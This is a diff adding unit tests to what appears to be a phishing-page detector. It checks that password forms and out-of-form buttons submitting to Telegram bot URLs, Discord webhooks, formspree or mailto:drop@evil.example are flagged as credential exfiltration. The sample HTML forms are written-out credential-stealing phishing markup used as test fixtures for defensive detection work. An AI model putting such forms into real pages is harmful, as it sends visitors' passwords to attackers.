@@ -81,6 +81,19 @@ describe("analyzePage", () => {
     expect(ids(separate, "https://shop.example/checkout")).not.toContain("page.exfiltration_endpoint");
   });
 
+  it("counts fields and buttons tied to a form from outside it", () => {
+    const html = `<form id="f" action="https://formspree.io/f/abc" method="post"><input name="user"></form><input type="password" form="f" name="pass">`;
+    expect(ids(html)).toContain("page.exfiltration_endpoint");
+    const outsideButton = `<form id="f" action="/login" method="post"><input type="password" name="pass"></form><button form="f" formaction="https://api.telegram.org/bot1:a/sendMessage">Go</button>`;
+    expect(analyzePage(outsideButton, new URL("https://evil-login.example/")).signals.find(s => s.id === "page.exfiltration_endpoint")?.severity).toBe("critical");
+  });
+
+  it("matches newer Discord webhook addresses and hosts written with a trailing dot", () => {
+    for (const action of ["https://discord.com/api/v10/webhooks/1/abc", "https://api.telegram.org./bot1:a/sendMessage"]) {
+      expect(ids(`<form action="${action}" method="post"><input type="password"></form>`), action).toContain("page.exfiltration_endpoint");
+    }
+  });
+
   it("checks a submit button's own formaction", () => {
     const html = `<form action="/login" method="post"><input type="password" name="pass"><button formaction="https://api.telegram.org/bot123:abc/sendMessage">Log in</button></form>`;
     expect(ids(html)).toContain("page.exfiltration_endpoint");
@@ -106,6 +119,7 @@ describe("analyzePage", () => {
     const page = analyzePage(`<form action="mailto:drop@evil.example" method="post"><input type="email"><input type="password"></form>`, new URL("https://evil-login.example/"));
     expect(page.signals.map(s => s.id)).toContain("page.password_form_mailto");
     expect(ids(`<form action="mailto:hello@bakery.example"><input name="name"><textarea name="order"></textarea></form>`, "https://bakery.example/")).toEqual([]);
+    expect(ids(`<form action="/login"><input type="password"><button formaction="mailto:drop@evil.example">Log in</button></form>`)).toContain("page.password_form_mailto");
   });
 
   it("detects obfuscated scripts and anti-analysis tricks", () => {
